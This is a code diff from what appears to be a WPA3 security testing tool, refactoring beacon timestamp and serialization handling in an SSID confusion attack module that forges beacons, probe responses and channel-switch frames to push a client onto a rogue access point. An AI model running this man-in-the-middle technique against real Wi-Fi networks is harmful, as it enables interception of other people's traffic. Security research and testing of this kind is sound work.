@@ -5,6 +5,7 @@
 #include "attacks/mc_mitm/ssid_confusion/ssid_helper.h"
 #include "attacks/mc_mitm/wifi_util.h"
 #include "interrupt.h"
+#include "net_parser/dot11/mgmt.h"
 #include "system/hw_capabilities.h"
 namespace wpa3_tester::ssid_confusion {
 using namespace std;
@@ -15,12 +16,12 @@ void SsidConfusion::run(RunStatus &rs, const int timeout_sec) {
 	const auto &att_cfg = rs.config().at("attack_config");
 	// scan for real AP beacon on real channel
 	setup_real_AP_RSN_frames(att_cfg.at("beacon_timeout_sec"));
-	const auto confused_beacon = make_confused_beacon(*beacon,
+	frame_raw_t confused_beacon = make_confused_beacon(beacon,
         rogue_ap.get(SK::mac), netconfig.rogue_channel, confused_ssid);
-    const frame_raw_t confused_beacon_raw = confused_beacon->serialize();
+    const frame_raw_t confused_beacon_raw = confused_beacon;
     probe_resp = beacon_to_probe_resp(confused_beacon_raw, netconfig.rogue_channel);
 	csa_frames = CSA_attack::get_CSA_frames(ap.get(SK::mac), netconfig.real_channel, netconfig.rogue_channel, &beacon_raw_, sta.get(SK::mac), true);
-	csa_ap_tsf0 = beacon->timestamp();
+	csa_ap_tsf0 = dot11::get_beacon_timestamp(beacon);
 	csa_capture_time = steady_clock::now();
 	const frame_raw_t legacy_raw = expected_vht_beacon_attack::build_legacy_beacon(beacon_raw_);
     // BPF: AP + client traffic only
@@ -43,7 +44,7 @@ void SsidConfusion::run(RunStatus &rs, const int timeout_sec) {
     rs.process_manager.write_log_all(ATTACK_START_tag);
     const auto start      = steady_clock::now();
     auto next_beacon      = steady_clock::now();
-    const uint64_t confused_beacon_ts0 = confused_beacon->timestamp();
+    const uint64_t confused_beacon_ts0 = dot11::get_beacon_timestamp(confused_beacon);
     while(!g_interrupted) {
         if(steady_clock::now() > start + seconds(timeout_sec)) {
             log(LogLevel::INFO, "Attack timeout");
@@ -69,9 +70,9 @@ void SsidConfusion::run(RunStatus &rs, const int timeout_sec) {
 		if(next_beacon <= steady_clock::now()) {
             sock_real->log_drops("sock_real");
             sock_rogue->log_drops("sock_rogue");
-            confused_beacon->timestamp(confused_beacon_ts0 +
+            dot11::set_beacon_timestamp(confused_beacon, confused_beacon_ts0 +
                 static_cast<uint64_t>(duration_cast<microseconds>(steady_clock::now() - start).count()));
-            send_to_rogue(*confused_beacon);
+            send_to_rogue(confused_beacon);
             if(client_state.get_state() < ClientState::GotMitm) {
                 CSA_attack::update_time_CSA_frames(csa_frames, csa_ap_tsf0, csa_capture_time);
             	for(auto &csa_frame : csa_frames) {
